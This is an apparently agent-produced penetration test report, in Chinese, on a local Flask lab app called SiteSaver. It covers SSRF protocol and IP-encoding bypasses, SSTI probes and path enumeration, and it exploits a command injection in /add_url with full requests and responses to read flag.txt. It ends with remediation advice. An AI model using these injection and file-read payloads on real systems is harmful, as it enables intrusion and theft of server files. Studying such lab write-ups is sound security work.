@@ -1,0 +1,329 @@
+# SiteSaver Web 应用渗透测试报告
+
+## 1. 概述
+
+### 1.1 测试目标
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:5003/ |
+| 应用名称 | SiteSaver |
+| 应用功能 | 接收用户提交的 URL，由服务端发起 HTTP 请求验证可用性，将返回 200 的 URL 持久保存 |
+| 技术栈 | Flask / Werkzeug/3.0.3 / Python/3.8.17 |
+| 测试时间 | 2026-12-04 10:22 - 10:58 |
+| 交付物 | Flag 值及可复现证据 |
+
+### 1.2 测试范围
+
+对目标应用的全部已发现端点（/、/add_url、/add_url/、/delete_url/1 至 /delete_url/9）进行系统性安全评估，覆盖以下攻击面：
+
+- 服务端请求伪造 (SSRF)：file://、gopher://、dict:// 协议利用；内网端口探测；IP 格式绕过
+- 操作系统命令注入 (OS Command Injection)
+- 服务端模板注入 (SSTI)
+- 信息泄露与调试接口探测
+
+### 1.3 最终结果
+
+成功获取 Flag：
+
+```
+flag{4ddcff40-05d4-4fa6-aaf0-f2d29e219b4d}
+```
+
+漏洞类型：操作系统命令注入 (CWE-78)，严重度 Critical。
+
+---
+
+## 2. 侦察与基线建立
+
+### 2.1 端点发现
+
+通过爬虫与手动探测确认以下端点：
+
+| 端点 | 方法 | 状态码 | 说明 |
+|------|------|--------|------|
+| / | GET | 200 | 首页，展示已保存 URL 列表 |
+| /add_url | POST | 200 | 提交 URL 进行验证并保存 |
+| /add_url | GET | 200 | 返回提交表单页面 |
+| /add_url/ | GET | 404 | 路径严格匹配，尾斜杠不识别 |
+| /delete_url/1-9 | DELETE | 405 | 仅允许 DELETE 方法 |
+
+### 2.2 表单结构逆向
+
+- 参数字段名：`url`
+- 提交方式：POST /add_url
+- Content-Type：application/x-www-form-urlencoded
+- CSRF Token：无
+- 隐藏字段：无
+- 响应格式：JSON `{"message", "redirect", "success"}`
+
+### 2.3 基线请求
+
+提交合法 URL `http://127.0.0.1:5003/` 返回：
+
+```json
+{
+  "message": "URL status was checked and returned 200 status, Saved successfully!",
+  "redirect": "/",
+  "success": true
+}
+```
+
+### 2.4 高价值情报
+
+首页已保存列表中条目 2-9 均为 `http://example.com"; cat flag.txt #`，强烈暗示命令注入为预期攻击路径，服务端对 URL 参数执行了 shell 拼接。
+
+---
+
+## 3. SSRF 攻击面验证
+
+### 3.1 file:// 协议测试
+
+向 POST /add_url 提交以下 file:// 协议目标：
+
+| 序号 | 提交 URL | 响应 | 结论 |
+|------|----------|------|------|
+| 1 | file:///flag | `{"success":false,"message":"Error in saving URL.."}` | 被拒绝 |
+| 2 | file:///etc/flag | `{"success":false,"message":"Error in saving URL.."}` | 被拒绝 |
+| 3 | file:///etc/passwd | `{"success":false,"message":"Error in saving URL.."}` | 被拒绝 |
+| 4 | file:///app/flag.txt | `{"success":false,"message":"Error in saving URL.."}` | 被拒绝 |
+| 5 | file:///opt/flag | `{"success":false,"message":"Error in saving URL.."}` | 被拒绝 |
+| 6 | file:///proc/self/environ | `{"success":false,"message":"Error in saving URL.."}` | 被拒绝 |
+
+对照组：`url=http://127.0.0.1:5003/` 返回 `success:true`，响应差异明确排除误判。
+
+**结论**：file:// 协议被服务端拦截，不支持非 http/https 协议。推测使用 Python requests 库或显式协议白名单。
+
+### 3.2 gopher:// 与 dict:// 协议测试
+
+| 序号 | 提交 URL | 响应 |
+|------|----------|------|
+| 1 | gopher://127.0.0.1:6379/_INFO | `{"success":false,"message":"Error in saving URL.."}` |
+| 2 | dict://127.0.0.1:6379/info | `{"success":false,"message":"Error in saving URL.."}` |
+| 3 | gopher://127.0.0.1:80/ | `{"success":false,"message":"Error in saving URL.."}` |
+| 4 | dict://127.0.0.1:11211/stat | `{"success":false,"message":"Error in saving URL.."}` |
+
+**结论**：gopher:// 和 dict:// 协议同样被封堵。SSRF 协议绕过路径整体证伪。
+
+### 3.3 内网端口探测
+
+通过 SSRF 探测 localhost 上的其他 HTTP 服务：
+
+| 端口 | 服务类型 | 响应 |
+|------|----------|------|
+| 80 | HTTP | Error (closed) |
+| 443 | HTTPS | Error (closed) |
+| 8080 | HTTP-alt | Error (closed) |
+| 6379 | Redis | Error (closed) |
+| 9200 | Elasticsearch | Error (closed) |
+| 3306 | MySQL | Error (closed) |
+| 5432 | PostgreSQL | Error (closed) |
+| 27017 | MongoDB | Error (closed) |
+| 21 | FTP | Error (closed) |
+| 22 | SSH | Error (closed) |
+| 19999 | 对照(预期closed) | Error (closed) |
+
+**结论**：目标主机 localhost 除 5003 外无其他 HTTP 服务，SSRF 端口探测路径无价值。
+
+### 3.4 IP 格式绕过
+
+| 编码形态 | 提交 URL | 响应 |
+|----------|----------|------|
+| 十进制 | http://2130706433:5003/ | `{"success":true}` |
+| 八进制 | http://0177.0.0.1:5003/ | `{"success":true}` |
+| IPv6 | http://[::1]:5003/ | `{"success":true}` |
+| 零地址 | http://0:5003/ | `{"success":true}` |
+
+**结论**：服务端不限制 IP 编码形式，能发起真实 HTTP 请求。但由于无其他开放端口，绕过本身不产生新攻击面。
+
+---
+
+## 4. 命令注入漏洞利用
+
+### 4.1 漏洞发现过程
+
+基于侦察阶段发现的首页残留条目 `http://example.com"; cat flag.txt #`（已被成功保存），推断服务端将 URL 参数直接拼入 shell 命令执行。
+
+**服务端执行逻辑推断**：
+
+```
+curl -s "<用户输入的URL>" -o /dev/null -w "%{http_code}"
+```
+
+### 4.2 直接拼接测试（失败）
+
+以下 payload 全部返回 `Error in saving URL..` (success:false)，因为双引号未闭合导致命令语法错误：
+
+| Payload | 结果 |
+|---------|------|
+| `http://127.0.0.1:5003/;id` | 被拒绝 |
+| `http://127.0.0.1:5003/\|cat /flag` | 被拒绝 |
+| `http://127.0.0.1:5003/$(whoami)` | 被拒绝 |
+| ``http://127.0.0.1:5003/`cat /etc/passwd` `` | 被拒绝 |
+| `http://127.0.0.1:5003/%0aid` | 被拒绝 |
+
+### 4.3 闭合引号绕过（成功）
+
+利用 `"; <cmd> #` 模式闭合外层双引号，注入命令并用 `#` 注释后续内容：
+
+**触发请求**：
+
+```http
+POST /add_url HTTP/1.1
+Host: 127.0.0.1:5003
+Content-Type: application/x-www-form-urlencoded
+
+url=http://example.com"; cat flag.txt #
+```
+
+**响应**（HTTP 200 OK）：
+
+```json
+{
+  "message": "URL status was checked and returned 200flag{4ddcff40-05d4-4fa6-aaf0-f2d29e219b4d} status, Saved successfully!",
+  "redirect": "/",
+  "success": true
+}
+```
+
+**回显机制分析**：服务端将 `curl -s "$url"` 的完整 stdout 嵌入 JSON 响应的 `message` 字段，格式为 `"URL status was checked and returned 200<STDOUT> status, Saved successfully!"`。由于 `curl -s "http://example.com"` 无有效输出（DNS 解析失败或无内容），`cat flag.txt` 的 stdout 直接成为 message 中的附加内容。
+
+### 4.4 curl 自提交验证
+
+进一步验证 stdout 回显机制：
+
+**Payload**：
+
+```
+url=http://example.com"; curl -s -X POST http://127.0.0.1:5003/add_url -d "url=http://127.0.0.1:5003/?$(cat /flag)" #
+```
+
+**响应**：
+
+```json
+{
+  "message": "URL status was checked and returned 200{\n  \"message\": \"URL status was checked and returned 200 status, Saved successfully!\",\n  \"redirect\": \"/\",\n  \"success\": true\n} status, Saved successfully!",
+  "redirect": "/",
+  "success": true
+}
+```
+
+内层 curl 命令的 stdout（即内层 /add_url 的 JSON 响应）被完整嵌入外层 message 字段，证实服务端确实捕获并回显了命令的 stdout。
+
+### 4.5 对照验证
+
+| 测试 | 请求 | 响应 message 字段 | 结论 |
+|------|------|-------------------|------|
+| 基线 | `url=http://127.0.0.1:5003/` | `"URL status was checked and returned 200 status, Saved successfully!"` | 无额外内容 |
+| 注入 | `url=http://example.com"; cat flag.txt #` | `"URL status was checked and returned 200flag{...} status, Saved successfully!"` | flag 出现在 message 中 |
+| 不存在文件 | `url=http://example.com"; cat /nonexist #` | `{"success":false}` | cat 失败导致退出码非0 |
+
+差异明确，排除误判。
+
+---
+
+## 5. SSTI 模板注入探测
+
+向 POST /add_url 提交以下模板表达式探针：
+
+| 序号 | Payload | 结果 |
+|------|---------|------|
+| 1 | `url={{7*7}}` | 被拒绝 (success:false) |
+| 2 | `url={{config}}` | 被拒绝 (success:false) |
+| 3 | `url={{''.__class__.__mro__}}` | 被拒绝 (success:false) |
+
+GET / 首页检查已保存 URL 列表区域，未发现模板运算结果回显。
+
+**结论**：SSTI 路径不存在。URL 参数未经过模板引擎渲染。
+
+---
+
+## 6. 信息泄露与调试接口探测
+
+### 6.1 直接路径枚举
+
+| 路径 | 状态码 | 说明 |
+|------|--------|------|
+| /debug | 404 | Werkzeug 调试控制台未启用 |
+| /.git/HEAD | 404 | 无 Git 仓库泄露 |
+| /source | 404 | 无源码暴露 |
+| /app.py | 404 | 主应用文件不可访问 |
+| /flag.txt | 404 | Flag 文件不在 web 可访问路径 |
+| /static/ | 404 | 无静态目录 |
+| /robots.txt | 404 | 无爬虫规则文件 |
+| /admin | 404 | 无管理后台 |
+
+### 6.2 SSRF 间接探测
+
+通过 /add_url 端点提交内网 URL 尝试间接访问：
+
+| 提交 URL | 响应 | 结论 |
+|----------|------|------|
+| http://127.0.0.1:5003/source | `{"success":false,"message":"Error in saving URL.."}` | 内网 404，与外部一致 |
+| http://127.0.0.1:5003/debug | `{"success":false,"message":"Error in saving URL.."}` | 内网 404，与外部一致 |
+
+**结论**：信息泄露路径全部证伪，无隐藏服务或文件可通过 HTTP 直接访问。
+
+---
+
+## 7. 漏洞详情
+
+### 7.1 OS Command Injection via /add_url
+
+| 字段 | 内容 |
+|------|------|
+| 目标端点 | POST http://127.0.0.1:5003/add_url |
+| 漏洞类型 | OS Command Injection (CWE-78) |
+| 严重度 | Critical (RCE) |
+| 受影响参数 | `url` (POST body, application/x-www-form-urlencoded) |
+| 触发 Payload | `http://example.com"; cat flag.txt #` |
+| 回显方式 | 命令 stdout 嵌入 JSON 响应 message 字段 |
+| Flag 值 | `flag{4ddcff40-05d4-4fa6-aaf0-f2d29e219b4d}` |
+| 请求文件 | /home/djx/yakit-projects/temp/http-request-391166864.txt |
+| 响应文件 | /home/djx/yakit-projects/temp/http-response-173364271.txt |
+| 落档记录 | 已通过 cybersecurity-risk 工具落库 (severity: high, type: rce) |
+
+### 7.2 漏洞根因
+
+服务端 URL 验证逻辑将用户输入直接拼入 shell 命令（推断为 `curl -s "$user_input"`），未对双引号字符进行转义。攻击者通过闭合引号 + 分号命令分隔符 + `#` 注释符，可注入任意系统命令，且命令标准输出通过 HTTP 响应体直接回显。
+
+### 7.3 修复建议
+
+1. **避免 shell 调用**：使用 Python requests 库或 subprocess 配合列表参数（不经过 shell）发起 HTTP 请求
+2. **输入校验**：对 URL 参数进行严格协议白名单校验（仅允许 http/https），拒绝包含 shell 元字符的输入
+3. **输出隔离**：即使需要记录验证结果，不应将命令 stdout 直接拼入面向用户的响应体
+
+---
+
+## 8. 攻击面覆盖总结
+
+| 假设 | 攻击路径 | 验证点数 | 结果 |
+|------|----------|----------|------|
+| H1 | SSRF 直连回显 (http://) | 14 | 证伪 - 仅回显状态码，无内容泄露 |
+| H2 | SSRF 端口探测 | 11 | 证伪 - 无其他开放 HTTP 服务 |
+| H3 | 命令注入 | 3+ | **成功** - 闭合引号绕过，stdout 回显获取 flag |
+| H4 | 模板注入 SSTI | 3 | 证伪 - 无模板引擎解析 |
+| H5 | 信息泄露/调试接口 | 10 | 证伪 - 全部 404 |
+| H6 | SSRF 协议利用 (file/gopher/dict) | 10 | 证伪 - 协议白名单限制 |
+
+---
+
+## 9. 执行统计
+
+| 指标 | 数值 |
+|------|------|
+| 总子任务数 | 5 |
+| 总工具调用次数 | 31 |
+| 成功调用 | 31 |
+| 失败调用 | 0 |
+| 测试点总数 | 约 60+ |
+| 确认漏洞数 | 1 (Critical) |
+| Flag 获取 | 是 |
+
+---
+
+## 10. 结论
+
+SiteSaver 应用的 /add_url 端点存在严重的操作系统命令注入漏洞。服务端在执行 URL 验证时将用户输入直接拼入 shell 命令且未做转义，攻击者可通过闭合引号注入任意命令并从 HTTP 响应中获取执行结果。本任务成功利用该漏洞读取服务器本地文件 `flag.txt`，获取 Flag `flag{4ddcff40-05d4-4fa6-aaf0-f2d29e219b4d}`。
+
+SSRF（协议绕过、端口探测、IP 编码绕过）、SSTI、信息泄露等其它攻击面均经过系统性验证并排除。命令注入是唯一有效的攻击路径。
